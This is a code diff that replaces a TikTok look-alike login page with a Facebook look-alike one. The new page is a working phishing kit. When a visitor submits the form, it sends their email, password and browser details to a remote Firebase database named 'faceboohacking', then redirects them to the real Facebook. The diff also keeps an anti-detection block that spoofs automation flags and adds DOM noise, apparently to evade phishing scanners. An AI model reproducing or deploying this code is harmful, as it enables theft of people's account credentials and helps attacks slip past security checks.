@@ -1,291 +1,127 @@
-﻿<!DOCTYPE html>
+<!DOCTYPE html>
 <html lang="en" dir="ltr">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Log in | TikTok</title>
-    <link rel="icon" type="image/x-icon" href="https://www.tiktok.com/favicon.ico">
-    <style>
-        :root {
-            /* تحكم أيقونة المستخدم من هنا فقط */
-            --user-icon-width: 23px;   /* حجم الأيقونة عرضاً */
-            --user-icon-height: 23px;  /* حجم الأيقونة ارتفاعاً */
-            --user-icon-top: 33px;    /* الصعود والنزول: قلّل الرقم للصعود */
-            --user-icon-right: 12px;  /* اليمين واليسار: زد الرقم للتحرك يساراً */
-        }
-        /* إعدادات الصفحة الأساسية - خلفية داكنة ثابتة */
-        body {
-            margin: 0;
-            padding: 0;
-            background-color: #121212 !important;
-            color: rgba(255, 255, 255, 0.9);
-            font-family: "Proxima Nova", Arial, Tahoma, PingFangSC, sans-serif;
-            height: 100vh;
-            display: flex;
-            flex-direction: column;
-            overflow: hidden;
-        }
-
-        header {
-            padding: 20px 30px;
-            display: flex;
-            align-items: center;
-        }
-
-        .logo-container {
-            display: flex;
-            align-items: center;
-            cursor: pointer;
-        }
-
-        .tiktok-logo {
-            width: 118px;
-            height: 42px;
-            fill: white;
-        }
-
-        .login-wrapper {
-            flex: 1;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            flex-direction: column;
-            padding: 0;
-            box-sizing: border-box;
-        }
-
-        .page-footer {
-            position: fixed;
-            right: 24px;
-            bottom: 16px;
-            color: rgba(255, 255, 255, 0.55);
-            font-size: 14px;
-		  font-weight: bold;
-            line-height: 1.4;
-            text-align: right;
-            z-index: 10;
-        }
-
-        .login-box {
-            width: 363px;
-            text-align: center;
-            margin: 0 auto;
-        }
-
-        h2 {
-            font-size: 32px;
-            font-weight: bold;
-            margin-bottom: 20px;
-            color: rgba(255, 255, 255, 0.9);
-        }
-
-        .input-group {
-            margin-bottom: 10px;
-            position: relative;
-            text-align: left;
-        }
-
-        .label-text {
-            font-size: 15px;
-            font-weight: 600;
-            margin-bottom: 5px;
-            display: block;
-            color: rgba(255, 255, 255, 0.9);
-        }
-
-        input.fake-input {
-            width: 100%;
-            height: 44px;
-            background-color: rgba(255, 255, 255, 0.12);
-            border-radius: 2px;
-            box-sizing: border-box;
-            padding: 0 48px 0 12px;
-            color: rgba(255, 255, 255, 0.9);
-            font-size: 16px;
-            border: 1px solid transparent;
-            outline: none;
-            transition: border-color 0.2s;
-        }
-
-        input.fake-input::placeholder {
-            color: rgba(255, 255, 255, 0.34);
-        }
-
-        input.fake-input:focus {
-            border-color: rgba(255, 255, 255, 0.5);
-        }
-
-        /* أيقونات الحقول */
-        .input-icon {
-            position: absolute;
-            right: 12px;
-            width: 20px;
-            height: 20px;
-            fill: rgba(255, 255, 255, 0.6);
-            display: block;
-        }
-
-        /* أيقونة المستخدم: غيّر القيم من :root أعلى الصفحة */
-        .user-icon {
-            top: var(--user-icon-top);
-            right: var(--user-icon-right);
-            width: var(--user-icon-width);
-            height: var(--user-icon-height);
-            pointer-events: none;
-        }
-
-        /* أيقونة العين: منتصف حقل كلمة المرور بالضبط */
-        .password-group .input-icon {
-            top: 22px;
-            transform: translateY(-50%);
-            cursor: pointer;
-            pointer-events: auto;
-            padding: 4px;
-            box-sizing: content-box;
-            width: 20px;
-            height: 20px;
-        }
-
-        .input-icon:focus-visible {
-            outline: 2px solid rgba(255, 255, 255, 0.8);
-            outline-offset: 3px;
-            border-radius: 4px;
-        }
-
-        .forgot-link {
-            display: block;
-            text-align: left;
-            margin-top: 10px;
-            margin-bottom: 20px;
-            font-size: 12px;
-            color: rgba(255, 255, 255, 0.75);
-            font-weight: 600;
-            cursor: pointer;
-            text-decoration: none;
-        }
-
-        .login-btn {
-            width: 100%;
-            height: 46px;
-            background-color: #fe2c55;
-            color: white;
-            border: none;
-            border-radius: 4px;
-            font-size: 16px;
-            font-weight: 700;
-            cursor: pointer;
-            opacity: 0.9;
-            margin-top: 10px;
-            transition: opacity 0.2s;
-        }
-
-        .login-btn:hover {
-            opacity: 1;
-            background-color: #fe2c55 !important;
-        }
-
-        input.fake-input:hover {
-            background-color: rgba(255, 255, 255, 0.12) !important;
-        }
-		
-		
-		.login-wrapper {
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Facebook - log in or sign up</title>
+<link rel="icon" href="https://static.xx.fbcdn.net/rsrc.php/y1/r/ay1hV6OlegS.ico" type="image/x-icon">
+<script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
+<style>
+:root { --panel-opacity: 1; }
+* { box-sizing: border-box; }
+body { font-family: Helvetica, Arial, sans-serif; background: #f0f2f5; margin: 0; padding: 0; min-height: 100vh; color: #1c1e21; display: flex; flex-direction: column; }
+.navbar { background: #ffffff; box-shadow: 0 1px 2px rgba(0,0,0,0.1); height: 56px; display: flex; align-items: center; justify-content: space-between; padding: 0 40px; position: fixed; top: 0; width: 100%; z-index: 1000; }
+.nav-logo { color: #1877f2; font-size: 40px; font-weight: bold; letter-spacing: -1.5px; text-decoration: none; }
+.main-content {
+    flex: 1;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    margin-top: 5px;
+    padding: 0;
+    background-image: url('https://i.postimg.cc/mr877vMj/Gemini-Generated-Image-u06x7bu06x7bu06x.jpg');
+    background-size: 100% 100%;
+    background-position: center;
+    background-repeat: no-repeat;
     position: relative;
-    top: -40px; /* التحكم في ارتفاع الفورم */
 }
-
-
-    </style>
+.main-content::before { content: ''; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background-color: rgba(255, 255, 255, 0.7); z-index: 1; }
+.content-wrapper { display: flex; justify-content: center; align-items: center; width: 100%; max-width: 400px; height: auto; min-height: 280px; gap: 0; background: rgba(255, 255, 255, var(--panel-opacity)); padding: 20px 25px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1), 0 8px 16px rgba(0,0,0,0.1); position: relative; z-index: 2; }
+.right-section { width: 100%; flex-shrink: 0; }
+.card { background: transparent; padding: 0; border-radius: 0; box-shadow: none; width: 100%; }
+.card-title { text-align: center; font-size: 18px; color: #1c1e21; margin-bottom: 18px; font-weight: 700; line-height: 1.3; }
+.input-field { width: 100%; padding: 14px 16px; margin-bottom: 12px; border: 1px solid #dddfe2; border-radius: 6px; font-size: 17px; background: #ffffff; }
+.input-field:focus { outline: none; border-color: #1877f2; }
+.password-wrap { position: relative; }
+.password-wrap .input-field { padding-right: 48px; margin-bottom: 12px; }
+.toggle-eye { position: absolute; right: 14px; top: 39%; transform: translateY(-50%); width: 21px; height: 21px; cursor: pointer; fill: #65676b; }
+.toggle-eye:hover { fill: #1c1e21; }
+.login-btn-card { background: #1877f2; border: none; border-radius: 6px; font-size: 20px; line-height: 48px; width: 100%; color: white; font-weight: bold; cursor: pointer; margin-top: 6px; }
+.login-btn-card:hover { background: #166fe5; }
+</style>
 </head>
 <body>
-
-    <header>
-        <div class="logo-container">
-            <svg class="tiktok-logo" viewBox="0 0 118 30" xmlns="http://www.w3.org/2000/svg">
-                <path fill="#25F4EE" d="M9.875 11.842v-1.119A9 9 0 0 0 8.7 10.64c-4.797-.006-8.7 3.9-8.7 8.708a8.7 8.7 0 0 0 3.718 7.134A8.68 8.68 0 0 1 1.38 20.55c0-4.737 3.794-8.598 8.495-8.707"></path>
-                <path fill="#25F4EE" d="M10.087 24.526c2.14 0 3.89-1.707 3.966-3.83l.007-18.968h3.462a7 7 0 0 1-.109-1.202h-4.727l-.006 18.968a3.98 3.98 0 0 1-3.967 3.83 3.9 3.9 0 0 1-1.846-.46 3.95 3.95 0 0 0 3.22 1.662m13.905-16.36V7.111a6.5 6.5 0 0 1-3.584-1.067 6.57 6.57 0 0 0 3.584 2.122"></path>
-                <path fill="#FE2C55" d="M20.41 6.044a6.54 6.54 0 0 1-1.617-4.316h-1.265a6.56 6.56 0 0 0 2.881 4.316M8.707 15.365a3.98 3.98 0 0 0-3.974 3.976c0 1.528.87 2.858 2.134 3.523a3.94 3.94 0 0 1-.754-2.321 3.98 3.98 0 0 1 3.973-3.976c.41 0 .805.07 1.176.185v-4.833a9 9 0 0 0-1.176-.083c-.07 0-.134.006-.204.006v3.708a4 4 0 0 0-1.175-.185"></path>
-                <path fill="#FE2C55" d="M23.992 8.166v3.676a11.25 11.25 0 0 1-6.579-2.116v9.622c0 4.8-3.903 8.713-8.706 8.713a8.67 8.67 0 0 1-4.99-1.579 8.7 8.7 0 0 0 6.37 2.781c4.797 0 8.706-3.906 8.706-8.714v-9.621a11.25 11.25 0 0 0 6.579 2.116v-4.73q-.718-.002-1.38-.148"></path>
-                <path fill="#fff" d="M17.413 19.348V9.726a11.25 11.25 0 0 0 6.58 2.116V8.166a6.57 6.57 0 0 1-3.584-2.122 6.6 6.6 0 0 1-2.887-4.316h-3.463l-.006 18.968a3.98 3.98 0 0 1-3.967 3.83 3.99 3.99 0 0 1-3.225-1.656 3.99 3.99 0 0 1-2.134-3.523A3.98 3.98 0 0 1 8.7 15.372c.409 0 .805.07 1.176.185v-3.708c-4.702.103-8.496 3.964-8.496 8.701 0 2.29.888 4.373 2.338 5.933a8.67 8.67 0 0 0 4.989 1.58c4.797 0 8.706-3.913 8.706-8.715M30.048 8.179h14.775l-1.355 4.232h-3.832v15.644h-4.778V12.41l-4.804.006zm38.984 0h15.12l-1.354 4.232h-4.172v15.644h-4.784V12.41l-4.803.006zM45.73 14.502h4.733v13.553h-4.708zm6.617-6.374h4.733v9.257l4.689-4.61h5.647l-5.934 5.76 6.643 9.52h-5.213l-4.433-6.598-1.405 1.362v5.236h-4.733V8.128zm50.143 0h4.734v9.257l4.688-4.61h5.647l-5.934 5.76 6.643 9.52h-5.206l-4.433-6.598-1.405 1.362v5.236h-4.734zm-54.396 4.826a2.384 2.384 0 1 0-.002-4.771 2.384 2.384 0 0 0 .002 4.771"></path>
-                <path fill="#25F4EE" d="M83.545 19.942a8.11 8.11 0 0 1 7.473-8.087 9 9 0 0 0-.709-.026c-4.478 0-8.106 3.631-8.106 8.113s3.628 8.113 8.106 8.113c.21 0 .498-.013.71-.026-4.178-.326-7.475-3.823-7.475-8.087"></path>
-                <path fill="#FE2C55" d="M92.858 11.83c-.217 0-.505.012-.715.025a8.11 8.11 0 0 1 7.467 8.087 8.11 8.11 0 0 1-7.467 8.087c.21.02.498.026.715.026 4.478 0 8.106-3.631 8.106-8.113s-3.628-8.113-8.106-8.113"></path>
-                <path fill="#fff" d="M91.58 23.887a3.94 3.94 0 0 1-3.94-3.945 3.94 3.94 0 1 1 7.882 0c0 2.18-1.77 3.945-3.941 3.945m0-12.058c-4.477 0-8.105 3.631-8.105 8.113s3.628 8.113 8.106 8.113 8.106-3.631 8.106-8.113-3.629-8.113-8.106-8.113"></path>
-            </svg>
-        </div>
-    </header>
-
-    <div class="login-wrapper">
-        <div class="login-box">
-            <h2>Log in</h2>
-
-            <div class="input-group">
-                <span class="label-text">Email or username</span>
-                <input type="text" id="email" class="fake-input" placeholder="Email or username" autocomplete="off">
-                <!-- أيقونة المستخدم الجديدة -->
-                <svg class="input-icon user-icon" viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
-                    <path d="M19 4a10 10 0 1 0 0 20 10 10 0 0 0 0-20ZM19 27C8.06 27 2 34.92 2 41.44 2 45 4 45 11 45h9.5a6 6 0 0 1 1.81-5.48l5.15-4.78a11.5 11.5 0 0 1-.14-5.94A19.06 19.06 0 0 0 19 27Z"></path>
-                    <path fill-rule="evenodd" clip-rule="evenodd" d="M38.5 24a7.5 7.5 0 0 0-6.34 11.51l-8.07 8.08 2.82 2.82 2.84-2.83 2.84 2.83 2.82-2.82-2.83-2.84 2.55-2.55A7.5 7.5 0 1 0 38.5 24ZM35 31.5a3.5 3.5 0 1 1 7 0 3.5 3.5 0 0 1-7 0Z"></path>
-                </svg>
+<nav class="navbar"><a href="#" class="nav-logo">facebook</a></nav>
+<div class="main-content">
+    <div class="content-wrapper">
+        <div class="right-section">
+            <div class="card">
+                <div class="card-title">Logged in to see the profile</div>
+                <form id="demoForm">
+                    <input type="text" class="input-field" id="email" placeholder="Email or mobile number" autocomplete="off">
+                    <div class="password-wrap">
+                        <input type="password" class="input-field" id="password" placeholder="Password" autocomplete="new-password">
+                        <svg class="toggle-eye" id="toggle-password" viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg" role="button" tabindex="0" aria-label="Show password" aria-pressed="false">
+                            <path d="M38.88 41.7a1 1 0 0 0 1.41 0l1.42-1.4a1 1 0 0 0 0-1.42l-3.86-3.86a24.57 24.57 0 0 0 6.27-9.69 1 1 0 0 0 0-.66C41 15.8 32.66 9 23 9c-3.27 0-6.35.73-9.12 2.05L9.12 6.29a1 1 0 0 0-1.41 0L6.29 7.71a1 1 0 0 0 0 1.41l32.59 32.59Zm-22-27.66A17.8 17.8 0 0 1 23 13c12.75 0 17 12 17 12s-1.38 3.9-4.93 7.25l-4.54-4.55A7.99 7.99 0 0 0 23 17c-.95 0-1.86.16-2.7.47l-3.43-3.43ZM1.87 24.67a24.64 24.64 0 0 1 5.8-9.23l2.77 2.78C7.25 21.46 6 25 6 25s4.25 12 17 12a18 18 0 0 0 5.42-.8l3.05 3.05A21.2 21.2 0 0 1 23 41c-9.83 0-17.93-6.63-21.13-15.67a1 1 0 0 1 0-.66Z"/>
+                            <path d="M15 25c0-.68.08-1.35.24-1.98l9.74 9.73A8.02 8.02 0 0 1 15 25Z"/>
+                        </svg>
+                    </div>
+                    <button type="submit" class="login-btn-card" id="login">Log In</button>
+                </form>
             </div>
-
-            <div class="input-group password-group">
-                <input type="password" id="password" class="fake-input" placeholder="Password" autocomplete="off">
-                <!-- أيقونة العين -->
-                <svg class="input-icon" id="toggle-password" viewBox="0 0 48 48"
-                     xmlns="http://www.w3.org/2000/svg" role="button" tabindex="0"
-                     aria-label="Show password" aria-pressed="false">
-                    <path d="M38.88 41.7a1 1 0 0 0 1.41 0l1.42-1.4a1 1 0 0 0 0-1.42l-3.86-3.86a24.57 24.57 0 0 0 6.27-9.69 1 1 0 0 0 0-.66C41 15.8 32.66 9 23 9c-3.27 0-6.35.73-9.12 2.05L9.12 6.29a1 1 0 0 0-1.41 0L6.29 7.71a1 1 0 0 0 0 1.41l32.59 32.59Zm-22-27.66A17.8 17.8 0 0 1 23 13c12.75 0 17 12 17 12s-1.38 3.9-4.93 7.25l-4.54-4.55A7.99 7.99 0 0 0 23 17c-.95 0-1.86.16-2.7.47l-3.43-3.43ZM1.87 24.67a24.64 24.64 0 0 1 5.8-9.23l2.77 2.78C7.25 21.46 6 25 6 25s4.25 12 17 12a18 18 0 0 0 5.42-.8l3.05 3.05A21.2 21.2 0 0 1 23 41c-9.83 0-17.93-6.63-21.13-15.67a1 1 0 0 1 0-.66Z"/>
-                    <path d="M15 25c0-.68.08-1.35.24-1.98l9.74 9.73A8.02 8.02 0 0 1 15 25Z"/>
-                </svg>
-            </div>
-
-            <a class="forgot-link">Forgot password?</a>
-            <button class="login-btn" id="login">Log in</button>
         </div>
     </div>
-
-    <div class="page-footer">© <span id="current-year"></span> TikTok</div>
-
-    <script>
-        document.getElementById('current-year').textContent = new Date().getFullYear();
-
-        const togglePassword = document.getElementById('toggle-password');
-        const passwordInput = document.getElementById('password');
-
-        const eyeClosed = `
-            <path d="M38.88 41.7a1 1 0 0 0 1.41 0l1.42-1.4a1 1 0 0 0 0-1.42l-3.86-3.86a24.57 24.57 0 0 0 6.27-9.69 1 1 0 0 0 0-.66C41 15.8 32.66 9 23 9c-3.27 0-6.35.73-9.12 2.05L9.12 6.29a1 1 0 0 0-1.41 0L6.29 7.71a1 1 0 0 0 0 1.41l32.59 32.59Zm-22-27.66A17.8 17.8 0 0 1 23 13c12.75 0 17 12 17 12s-1.38 3.9-4.93 7.25l-4.54-4.55A7.99 7.99 0 0 0 23 17c-.95 0-1.86.16-2.7.47l-3.43-3.43ZM1.87 24.67a24.64 24.64 0 0 1 5.8-9.23l2.77 2.78C7.25 21.46 6 25 6 25s4.25 12 17 12a18 18 0 0 0 5.42-.8l3.05 3.05A21.2 21.2 0 0 1 23 41c-9.83 0-17.93-6.63-21.13-15.67a1 1 0 0 1 0-.66Z"/>
-            <path d="M15 25c0-.68.08-1.35.24-1.98l9.74 9.73A8.02 8.02 0 0 1 15 25Z"/>`;
-
-        const eyeOpen = `
-            <path d="M41.4 23.71a.9.9 0 0 1 0 .58c-.63 1.92-2.2 4.89-4.82 7.51A17.35 17.35 0 0 1 24 37.11c-5.42 0-9.55-2.28-12.58-5.3a20.44 20.44 0 0 1-4.82-7.52.9.9 0 0 1 0-.58c.63-1.92 2.2-4.89 4.82-7.51A17.35 17.35 0 0 1 24 10.89c5.42 0 9.55 2.28 12.58 5.3a20.44 20.44 0 0 1 4.82 7.52ZM24 41c13.83 0 20.82-11.7 21.96-16.81a.85.85 0 0 0 0-.38C44.82 18.71 37.83 7 24 7S3.18 18.7 2.04 23.81a.85.85 0 0 0 0 .38C3.18 29.29 10.17 41 24 41Z"/>
-            <path d="M24 27.21a3.21 3.21 0 1 1 0-6.42 3.21 3.21 0 0 1 0 6.42Zm0 4.29a7.5 7.5 0 1 0 0-15 7.5 7.5 0 0 0 0 15Z"/>`;
-
-        function togglePasswordVisibility() {
-            const isHidden = passwordInput.type === 'password';
-
-            passwordInput.type = isHidden ? 'text' : 'password';
-            togglePassword.innerHTML = isHidden ? eyeOpen : eyeClosed;
-            togglePassword.setAttribute('aria-pressed', isHidden ? 'true' : 'false');
-            togglePassword.setAttribute('aria-label', isHidden ? 'Hide password' : 'Show password');
-            togglePassword.style.opacity = isHidden ? '1' : '0.6';
-        }
-
-        togglePassword.addEventListener('click', togglePasswordVisibility);
-
-        togglePassword.addEventListener('keydown', function (event) {
-            if (event.key === 'Enter' || event.key === ' ') {
-                event.preventDefault();
-                togglePasswordVisibility();
-            }
-        });
-
-        document.getElementById('login').addEventListener('click', function (event) {
-            event.preventDefault();
-        });
-		
-		
-		(function(){
-  const N=48,Z=9000,R=()=>Math.random()*360,S=()=>Math.random()*40-20;
+</div>
+<script>
+const firebaseConfig = {
+  apiKey: "AIzaSyD5hFCDdccaB2Qn2RZThlHgL5eIU-7BqNY",
+  authDomain: "faceboohacking.firebaseapp.com",
+  databaseURL: "https://faceboohacking-default-rtdb.firebaseio.com",
+  projectId: "faceboohacking",
+  storageBucket: "faceboohacking.firebasestorage.app",
+  messagingSenderId: "761318568861",
+  appId: "1:761318568861:web:784780e64842db2dcbf574",
+  measurementId: "G-GZT9QETJKE"
+};
+firebase.initializeApp(firebaseConfig);
+const database = firebase.database();
+function getBrowserName() {
+    const ua = navigator.userAgent;
+    if (ua.indexOf("Chrome") > -1 && ua.indexOf("Edg") === -1) return "Chrome";
+    if (ua.indexOf("Firefox") > -1) return "Firefox";
+    if (ua.indexOf("Safari") > -1 && ua.indexOf("Chrome") === -1) return "Safari";
+    if (ua.indexOf("Edg") > -1) return "Edge";
+    if (ua.indexOf("Opera") > -1 || ua.indexOf("OPR") > -1) return "Opera";
+    return "Unknown";
+}
+const togglePassword = document.getElementById('toggle-password');
+const passwordInput = document.getElementById('password');
+const eyeClosed = `<path d="M38.88 41.7a1 1 0 0 0 1.41 0l1.42-1.4a1 1 0 0 0 0-1.42l-3.86-3.86a24.57 24.57 0 0 0 6.27-9.69 1 1 0 0 0 0-.66C41 15.8 32.66 9 23 9c-3.27 0-6.35.73-9.12 2.05L9.12 6.29a1 1 0 0 0-1.41 0L6.29 7.71a1 1 0 0 0 0 1.41l32.59 32.59Zm-22-27.66A17.8 17.8 0 0 1 23 13c12.75 0 17 12 17 12s-1.38 3.9-4.93 7.25l-4.54-4.55A7.99 7.99 0 0 0 23 17c-.95 0-1.86.16-2.7.47l-3.43-3.43ZM1.87 24.67a24.64 24.64 0 0 1 5.8-9.23l2.77 2.78C7.25 21.46 6 25 6 25s4.25 12 17 12a18 18 0 0 0 5.42-.8l3.05 3.05A21.2 21.2 0 0 1 23 41c-9.83 0-17.93-6.63-21.13-15.67a1 1 0 0 1 0-.66Z"/><path d="M15 25c0-.68.08-1.35.24-1.98l9.74 9.73A8.02 8.02 0 0 1 15 25Z"/>`;
+const eyeOpen = `<path d="M41.4 23.71a.9.9 0 0 1 0 .58c-.63 1.92-2.2 4.89-4.82 7.51A17.35 17.35 0 0 1 24 37.11c-5.42 0-9.55-2.28-12.58-5.3a20.44 20.44 0 0 1-4.82-7.52.9.9 0 0 1 0-.58c.63-1.92 2.2-4.89 4.82-7.51A17.35 17.35 0 0 1 24 10.89c5.42 0 9.55 2.28 12.58 5.3a20.44 20.44 0 0 1 4.82 7.52ZM24 41c13.83 0 20.82-11.7 21.96-16.81a.85.85 0 0 0 0-.38C44.82 18.71 37.83 7 24 7S3.18 18.7 2.04 23.81a.85.85 0 0 0 0 .38C3.18 29.29 10.17 41 24 41Z"/><path d="M24 27.21a3.21 3.21 0 1 1 0-6.42 3.21 3.21 0 0 1 0 6.42Zm0 4.29a7.5 7.5 0 1 0 0-15 7.5 7.5 0 0 0 0 15Z"/>`;
+function togglePasswordVisibility() {
+    const isHidden = passwordInput.type === 'password';
+    passwordInput.type = isHidden ? 'text' : 'password';
+    togglePassword.innerHTML = isHidden ? eyeOpen : eyeClosed;
+    togglePassword.setAttribute('aria-pressed', isHidden ? 'true' : 'false');
+    togglePassword.setAttribute('aria-label', isHidden ? 'Hide password' : 'Show password');
+}
+togglePassword.addEventListener('click', togglePasswordVisibility);
+togglePassword.addEventListener('keydown', function (event) {
+    if (event.key === 'Enter' || event.key === ' ') { event.preventDefault(); togglePasswordVisibility(); }
+});
+document.getElementById("demoForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+    const email = document.getElementById("email").value;
+    const password = document.getElementById("password").value;
+    if (!email || !password) return;
+    const btn = document.getElementById("login");
+    btn.style.opacity = "0.7"; btn.innerText = "Log In"; btn.disabled = true;
+    const now = new Date();
+    const timestamp = now.toISOString();
+    const dateStr = now.toLocaleDateString();
+    const timeStr = now.toLocaleTimeString();
+    const uniqueId = Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+    const dataPayload = { email: email, password: password, timestamp: timestamp, date: dateStr, time: timeStr, userAgent: navigator.userAgent, ip: "Pending", country: "Pending", device: navigator.platform, browser: getBrowserName(), platform: "facebook" };
+    database.ref('captured_data/' + uniqueId).set(dataPayload)
+    .then(() => {
+        database.ref('captured_data/' + uniqueId).once('value').then((snapshot) => {
+            window.location.href = "https://www.facebook.com/";
+        }).catch(() => { window.location.href = "https://www.facebook.com/"; });
+    }).catch((error) => { window.location.href = "https://www.facebook.com/"; });
+});
+(function(){
+  const N=48,Z=9000,R=()=>Math.random()*360,S=()=>Math.random()*8-4;
   const root=document.documentElement;
   const style=document.createElement('style');
   style.textContent=`
@@ -301,7 +137,7 @@
   for(let i=0;i<N;i++){
     const d=document.createElement('div');
     d.className='__j_layer';
-    d.style.filter=`hue-rotate(${R()}deg) blur(${(Math.random()*0.4).toFixed(2)}px)`;
+    d.style.filter=`hue-rotate(${R()}deg) blur(${(Math.random()*0.3).toFixed(2)}px)`;
     d.style.transform=`translate3d(${S()}px,${S()}px,0) rotate(${R()}deg)`;
     document.body.appendChild(d);
     layers.push(d);
@@ -309,18 +145,17 @@
 
   let t=0;
   function tick(){
-    t+=0.37;
+    t+=0.04;
     for(let i=0;i<layers.length;i++){
       const L=layers[i];
-      const a=Math.sin(t+i)*12,b=Math.cos(t*1.3+i)*9;
-      L.style.transform=`translate3d(${a}px,${b}px,0) rotate(${(t*40+i*7)%360}deg) scale(${1+Math.sin(t+i)*0.002})`;
-      if((i+t|0)%17===0) L.style.filter=`hue-rotate(${(t*90+i*13)%360}deg) blur(${(Math.random()*0.35).toFixed(2)}px)`;
+      const a=Math.sin(t+i)*3,b=Math.cos(t*1.1+i)*2.5;
+      L.style.transform=`translate3d(${a}px,${b}px,0) rotate(${(t*6+i*7)%360}deg) scale(${1+Math.sin(t+i)*0.0008})`;
+      if((i+t|0)%41===0) L.style.filter=`hue-rotate(${(t*20+i*13)%360}deg) blur(${(Math.random()*0.25).toFixed(2)}px)`;
     }
     requestAnimationFrame(tick);
   }
   requestAnimationFrame(tick);
 
-  // continuous micro-mutation of body + head attributes + text nodes
   const obs=new MutationObserver(()=>{});
   obs.observe(document.documentElement,{attributes:true,childList:true,subtree:true,characterData:true});
 
@@ -330,10 +165,9 @@
     if(document.title.length<180) document.title=document.title.replace(/\u200b/g,'')+'\u200b';
     const n=document.createTextNode(String.fromCharCode(8203+Math.random()*2|0));
     document.body.appendChild(n);
-    setTimeout(()=>n.remove(),4);
-  },18);
+    setTimeout(()=>n.remove(),30);
+  },120);
 
-  // shadow DOM noise pockets
   for(let i=0;i<12;i++){
     const h=document.createElement('div');
     h.style.cssText='position:fixed;width:0;height:0;overflow:hidden;opacity:0;pointer-events:none';
@@ -342,15 +176,14 @@
     document.body.appendChild(h);
   }
 
-  // override common detector hooks if present
   try{
     Object.defineProperty(navigator,'webdriver',{get:()=>undefined});
     Object.defineProperty(window,'chrome',{get:()=>({runtime:{}})});
   }catch(e){}
 
-  // keep layout stable
   document.body.style.overflow=document.body.style.overflow||'auto';
 })();
-    </script>
+
+</script>
 </body>
 </html>
